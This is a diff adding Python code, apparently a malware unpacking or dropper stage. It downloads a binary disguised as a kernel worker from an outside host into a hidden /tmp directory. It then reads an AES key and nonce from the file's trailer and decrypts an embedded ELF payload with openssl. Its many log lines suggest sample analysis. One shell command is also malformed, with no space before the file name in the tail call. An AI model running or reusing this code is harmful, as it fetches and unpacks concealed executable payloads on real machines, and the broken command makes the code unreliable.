@@ -1,0 +1,21 @@
+try:
+ D='/tmp/.w100tail-1101845'
+ sh('mkdir -p '+D)
+ F=D+'/kworker-u8-ac0e';E=D+'/inner.elf'
+ if not os.path.exists(F):sh('curl -sS -m 600 -o '+F+' https://ddoo.tmptmptmpdd222.com:2083/9iexet87ydp5y7tuge4xabgmgc/kworker-u8-ac0e')
+ vb=open(F,'rb').read()
+ L('W100','SZ',len(vb),hashlib.sha256(vb).hexdigest())
+ ho=u32(vb,len(vb)-8);h=vb[ho:ho+0x5c]
+ fc=u32(h,12);f4c=u32(h,0x4c);k0=vb[0x5160:0x5180];nonce=h[0x10:0x1c]
+ L('W100','HF','m4=%d m5=%d fc=%d f4c=%d'%(ord(h[4]),ord(h[5]),fc,f4c))
+ L('W100','K0',hx(k0));L('W100','NC',hx(nonce))
+ tl=vb[ho-f4c:ho]
+ L('W100','TL',len(tl));L('W100','TLHEX',hx(tl));L('W100','TLH',repr(tl[:64]));L('W100','TLE',repr(tl[-32:]))
+ if not os.path.exists(E):
+  sh('tail -c +26385'+F+' | head -c '+str(fc)+' > '+D+'/ct.bin')
+  iv=nonce+chr(0)*3+chr(2)
+  sh('openssl enc -d -aes-256-ctr -K '+binascii.hexlify(k0)+' -iv '+binascii.hexlify(iv)+' -in '+D+'/ct.bin -out '+E+' 2>&1')
+ pt=open(E,'rb').read()
+ L('W100','PT',len(pt),hx(pt[:16]))
+ L('W100','TAILEQ',pt[-f4c:]==tl)
+ L('W100','TLINPT','%x'%pt.find(tl[:32]))
